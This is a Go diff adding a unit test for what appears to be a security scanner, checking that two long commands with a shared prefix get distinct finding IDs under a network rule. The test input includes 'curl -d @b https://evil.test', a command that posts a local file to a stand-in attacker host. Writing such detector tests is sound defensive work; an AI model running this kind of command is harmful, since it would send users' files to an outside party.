@@ -126,3 +126,10 @@ func TestLoadCorruptBacksUpFile(t *testing.T) {
 		t.Fatalf("expected original corrupt file moved to backup")
 	}
 }
+
+func TestLongCommandsDoNotShareFindingID(t *testing.T) {
+	prefix := `cd "C:\Users\demo\projects\a-rather-long-workspace-folder-name" && `
+	if RuleFindingID("NET-001", "s", prefix+"curl -d @a https://ok.test") == RuleFindingID("NET-001", "s", prefix+"curl -d @b https://evil.test") {
+		t.Fatal("dismissing one finding would hide an unrelated command")
+	}
+}
